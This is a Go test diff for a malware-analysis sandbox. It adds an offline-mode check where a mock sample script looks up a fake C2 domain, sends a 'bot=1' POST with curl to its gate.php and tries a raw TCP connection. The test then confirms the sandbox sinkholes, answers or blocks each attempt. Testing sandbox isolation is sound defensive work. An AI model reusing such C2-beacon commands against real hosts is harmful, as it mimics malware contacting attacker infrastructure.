@@ -132,6 +132,7 @@ func TestRealCherryOnLibvirtEndToEnd(t *testing.T) {
 		virsh("undefine", domain, "--snapshots-metadata", "--nvram")
 		virsh("net-destroy", network)
 		virsh("net-undefine", network)
+		virsh("nwfilter-undefine", domain+"_filter") // the VM's offline filter (#34)
 		if !firewallBefore {
 			if out, err := exec.Command("sudo", "-n", cherry, "firewall", "-remove").CombinedOutput(); err != nil {
 				t.Logf("cherry firewall -remove: %v %s", err, out)
@@ -533,4 +534,75 @@ subprocess.Popen([pglog_path], start_new_session=True)
 		}, func() string { return fmt.Sprintf("%d bytes\n%s", len(pc), diag()) })
 		t.Logf("PCAP: %d bytes", len(pc))
 	}
+
+	// ---- 6. The same, offline (#34): fake internet, nothing leaves ----
+	// The sample resolves and calls a C2 that does not exist, and tries a raw
+	// TCP connection to a public address; it writes what it saw to /tmp,
+	// which the agent uploads as dropped files.
+	const offC2 = "c2.cherry-e2e-offline.org"
+	offScript := "#!/bin/sh\n" +
+		"getent hosts " + offC2 + " > /tmp/offline-dns.txt\n" +
+		"curl -s -m 20 -d bot=1 http://" + offC2 + "/gate.php > /tmp/offline-http.txt\n" +
+		"python3 -c \"import socket\ntry:\n socket.create_connection(('1.1.1.1', 853), timeout=8); print('connected')\n" +
+		"except Exception as e: print('blocked', e)\" > /tmp/offline-tcp.txt\n"
+	zb.Reset()
+	zw = zip.NewWriter(&zb)
+	w, _ = zw.Create("offline.sh")
+	w.Write([]byte(offScript))
+	zw.Close()
+	offZip := filepath.Join(root, "offline.zip")
+	os.WriteFile(offZip, zb.Bytes(), 0o644)
+	ui("Run a sample offline: Network = Offline, choose offline.zip", chromedp.SetValue(chromedp.ID("net"), "1"),
+		chromedp.SetUploadFiles(chromedp.ID("sample"), []string{offZip}))
+	ui("click Run sample", chromedp.Click(chromedp.ID("b-run")), outHas("Running offline.zip", 3*time.Minute))
+	getState()
+	run.Session = state.Session
+	waitForLong(t, 90*time.Second, "the offline session start", func() bool { return view() && len(v.Tree) > 0 }, diag)
+	screen()
+	time.Sleep(6 * time.Second)
+	typeLine("sh Desktop/temp/offline.sh", 3*time.Second)
+	drop := func(path string) string {
+		c := has(v.File, func(c analysis.Card) bool { return field(c, "Path") == path && c.Download != "" })
+		if c == nil {
+			return ""
+		}
+		r, err := http.Get(lvUI + "/api/sessions/" + run.Session + "/drops/" + c.Download)
+		if err != nil {
+			return ""
+		}
+		defer r.Body.Close()
+		b, _ := io.ReadAll(r.Body)
+		return string(b)
+	}
+	offChecks := map[string]func() bool{
+		"DNS answered with the host": func() bool {
+			return has(v.DNS, func(c analysis.Card) bool {
+				return strings.TrimSuffix(field(c, "Name"), ".") == offC2 && strings.Contains(c.Summary, lvHostIP)
+			}) != nil
+		},
+		"C2 request recorded": func() bool {
+			return has(v.HTTP, func(c analysis.Card) bool { return strings.Contains(c.Summary, "http://"+offC2+"/gate.php") }) != nil
+		},
+		"guest resolved the C2 to the host": func() bool { return strings.HasPrefix(drop("/tmp/offline-dns.txt"), lvHostIP+" ") },
+		"guest got Cherry's page":           func() bool { return strings.Contains(drop("/tmp/offline-http.txt"), "It works.") },
+		"raw TCP out was blocked":           func() bool { return strings.HasPrefix(drop("/tmp/offline-tcp.txt"), "blocked") },
+	}
+	offMissing := func() []string {
+		var m []string
+		for name, ok := range offChecks {
+			if !ok() {
+				m = append(m, name)
+			}
+		}
+		return m
+	}
+	waitForLong(t, 2*time.Minute, "every offline check", func() bool { return view() && len(offMissing()) == 0 }, func() string {
+		shot("libvirt-4-offline-timeout")
+		return fmt.Sprintf("missing %v; tcp file %q\n%s", offMissing(), drop("/tmp/offline-tcp.txt"), diag())
+	})
+	shot("libvirt-4-offline-done")
+	ui("Activity tab: the offline run", tab("activity"))
+	time.Sleep(2 * pace)
+	ui("Run tab: click Stop VM", tab("run"), chromedp.Click(chromedp.ID("b-stop")), outHas("Stopping VM for", time.Minute))
+	t.Logf("offline run: C2 lookup sinkholed to %s, request answered by Cherry, raw TCP blocked", lvHostIP)
 }
